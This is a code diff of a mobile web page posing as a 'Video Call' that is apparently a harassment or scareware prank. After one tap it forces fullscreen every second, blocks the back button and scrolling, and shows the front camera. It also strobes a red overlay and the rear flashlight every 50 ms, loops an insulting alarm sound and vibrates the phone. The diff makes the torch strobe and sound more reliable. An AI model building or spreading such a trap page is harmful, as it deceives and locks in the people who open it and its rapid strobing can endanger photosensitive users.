@@ -5,7 +5,6 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <title>Video Call</title>
     <style>
-        /* Kunci layar total */
         html, body {
             margin: 0; padding: 0; width: 100%; height: 100%;
             overflow: hidden; position: fixed; top: 0; left: 0;
@@ -15,7 +14,6 @@
             user-select: none; -webkit-user-select: none;
         }
 
-        /* Kamera Depan Fullscreen (Efek Cermin) */
         #kameraDepan {
             position: fixed; top: 0; left: 0; width: 100%; height: 100%;
             object-fit: cover; z-index: 50;
@@ -23,7 +21,6 @@
             transform: scaleX(-1); 
         }
 
-        /* Flash Merah Kedap-kedip */
         .flash-layer {
             position: absolute; top: 0; left: 0; width: 100%; height: 100%;
             background-color: red; z-index: 10;
@@ -32,7 +29,6 @@
         }
         @keyframes flashAnim { 0% { opacity: 0; } 100% { opacity: 0.4; } }
 
-        /* Tampilan Awal */
         #tapToStart {
             position: fixed; top: 0; left: 0; width: 100%; height: 100%;
             background: #000; z-index: 9999;
@@ -50,12 +46,9 @@
         KETUK LAYAR UNTUK MEMULAI
     </div>
 
-    <!-- Video untuk nampilin kamera depan -->
-    <video id="kameraDepan" autoplay playsinline></video>
-
+    <video id="kameraDepan" autoplay playsinline muted></video>
     <div class="flash-layer"></div>
 
-    <!-- Ganti suara.mp3 dengan file suara "You are an idiot" -->
     <audio id="alarmSound" loop>
         <source src="suara.mp3" type="audio/mpeg">
     </audio>
@@ -71,7 +64,6 @@
         let isFlashOn = false;
         let isStarted = false;
 
-        // Fungsi Fullscreen
         function masukFullscreen() {
             const elem = document.documentElement;
             if (elem.requestFullscreen) { elem.requestFullscreen().catch(e => {}); }
@@ -79,7 +71,16 @@
             if (screen.orientation && screen.orientation.lock) { screen.orientation.lock('portrait').catch(e => {}); }
         }
 
-        // Fungsi Nyalain Kamera Depan
+        // 1. FUNGSI SUARA (Dipanggil pas tap)
+        function playSound() {
+            alarm.play().then(() => {
+                console.log("Suara jalan");
+            }).catch(err => {
+                console.log("Suara gagal: ", err);
+            });
+        }
+
+        // 2. FUNGSI KAMERA DEPAN
         async function nyalainKameraDepan() {
             try {
                 frontCameraStream = await navigator.mediaDevices.getUserMedia({ 
@@ -88,15 +89,16 @@
                 kameraDepan.srcObject = frontCameraStream;
                 kameraDepan.style.display = 'block';
             } catch (err) {
-                console.log("Kamera depan ditolak");
+                console.log("Kamera depan gagal");
             }
         }
 
-        // Fungsi Nyalain Flash Kamera Belakang
+        // 3. FUNGSI FLASH BELAKANG (Dipanggil terpisah biar nggak bentrok)
         async function nyalainFlashBelakang() {
             try {
+                // Paksa minta kamera belakang
                 backCameraStream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: "environment" } 
+                    video: { facingMode: { exact: "environment" } } 
                 });
                 const track = backCameraStream.getVideoTracks()[0];
                 const capabilities = track.getCapabilities();
@@ -106,15 +108,19 @@
                         try {
                             isFlashOn = !isFlashOn;
                             await track.applyConstraints({ advanced: [{ torch: isFlashOn }] });
-                        } catch (e) {}
+                        } catch (e) {
+                            // Abaikan error kalau HP nggak support
+                        }
                     }, 50); 
+                    console.log("Flash belakang jalan");
+                } else {
+                    console.log("HP ini nggak support flash/torch");
                 }
             } catch (err) {
-                console.log("Kamera belakang/flash ditolak");
+                console.log("Izin kamera belakang ditolak atau kamera dipakai aplikasi lain");
             }
         }
 
-        // Aksi saat layar disentuh pertama kali
         tapToStart.addEventListener('click', function(e) {
             if (isStarted) return;
             isStarted = true;
@@ -122,25 +128,24 @@
             masukFullscreen();
             tapToStart.style.display = 'none';
 
-            // 1. Nyalain Kamera Depan
+            // 1. Mainkan Suara (Paling awal karena dipicu tap)
+            playSound();
+
+            // 2. Nyalain Kamera Depan
             nyalainKameraDepan();
 
-            // 2. Nyalain Flash Kamera Belakang
-            nyalainFlashBelakang();
+            // 3. Nyalain Flash Belakang (Kasih jeda dikit biar HP nggak nge-hang)
+            setTimeout(() => {
+                nyalainFlashBelakang();
+            }, 500);
 
-            // 3. Mainkan Suara
-            alarm.play().catch(err => {});
-
-            // 4. Getar kencang
             if (navigator.vibrate) { navigator.vibrate([500, 200, 500, 200, 500]); }
         });
 
-        // Paksa Fullscreen terus-terusan
         setInterval(() => {
             if (!document.fullscreenElement && !document.webkitFullscreenElement) { masukFullscreen(); }
         }, 1000);
 
-        // Anti Keluar
         history.pushState(null, null, location.href);
         window.onpopstate = function () { history.pushState(null, null, location.href); };
         document.addEventListener('touchmove', function(e) { e.preventDefault(); }, { passive: false });
